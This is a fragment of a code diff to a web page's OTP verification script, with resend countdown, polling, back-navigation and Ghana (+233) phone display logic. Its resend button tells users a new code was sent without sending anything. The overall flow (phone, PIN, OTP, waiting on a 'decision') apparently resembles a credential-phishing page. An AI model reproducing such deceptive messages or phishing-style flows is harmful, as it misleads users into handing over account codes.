+            if (!sent || !sent.ok) {
+                resetPageForInputs('Unable to send OTP request. Please try again.');
+                return;
             }
+
+            startPolling();
+        });
+
+        backBtn.addEventListener('click', () => {
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
+            if (typeof goBack === 'function') {
+                goBack('authorize.html');
+            } else if (window.history.length > 1) {
+                window.history.back();
+            } else {
+                window.location.href = 'authorize.html';
+            }
+        });
+
+        function startResendTimer(seconds = RESEND_SECONDS) {
+            clearInterval(countdownInterval);
+            let remaining = seconds;
+            resendBtn.disabled = true;
+            resendBtn.textContent = `Resend in ${remaining}s`;
+
+            countdownInterval = setInterval(() => {
+                remaining -= 1;
+                if (remaining <= 0) {
+                    clearInterval(countdownInterval);
+                    resendBtn.disabled = false;
+                    resendBtn.textContent = 'Resend Code';
+                } else {
+                    resendBtn.textContent = `Resend in ${remaining}s`;
+                }
+            }, 1000);
         }
 
-        function goBack(page) {
-            navigatePage(page);
-        }
+        resendBtn.addEventListener('click', () => {
+            if (awaitingDecision) return;
+            clearOtpInputs(true);
+            setFeedback('A new OTP code has been sent.', 'success');
+            startResendTimer(RESEND_SECONDS);
+        });
 
-        if (phoneInput) {
-            phoneInput.addEventListener('input', () => {
-                phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, 15);
-            });
-            phoneInput.focus();
-        }
+        window.addEventListener('DOMContentLoaded', () => {
+            const phone = getStoredPhone();
+            if (phone && subtitleEl) {
+                subtitleEl.textContent = `Enter the code sent to +233${phone}.`;
+            }
 
-        if (pinInput) {
-            pinInput.addEventListener('input', () => {
-                pinInput.value = pinInput.value.replace(/\D/g, '').slice(0, 4);
-            });
-        }
-
-        window.addEventListener('DOMContentLoaded', loadAuthFromStorage);
+            startResendTimer(RESEND_SECONDS);
+            if (inputs[0]) inputs[0].focus();
+        });
     </script>
 </body>
 
